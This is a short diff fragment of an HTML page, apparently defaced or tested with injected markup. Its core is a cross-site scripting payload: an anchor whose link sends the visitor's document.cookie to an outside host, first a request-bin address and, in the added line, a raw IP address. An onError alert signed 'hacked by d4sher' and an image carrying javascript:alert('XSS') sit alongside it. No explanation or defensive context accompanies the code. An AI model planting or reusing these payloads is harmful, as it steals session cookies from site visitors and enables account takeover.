@@ -4,5 +4,5 @@
 
 <</p>
 </div><div>>
-<A HREF="https://requestb.in/1bakrhx1?cookies='+(document.cookie)" onClick="" onLoad="">XSS</A>
+<A HREF="https://187.162.217.94?cookies='+(document.cookie)" onError="alert(hacked by d4sher)">XSS</A>
 <img src="https://i.ytimg.com/vi/BQCFKh-i33c/maxresdefault.jpg" alt="injected" title="javascript:alert('XSS');">
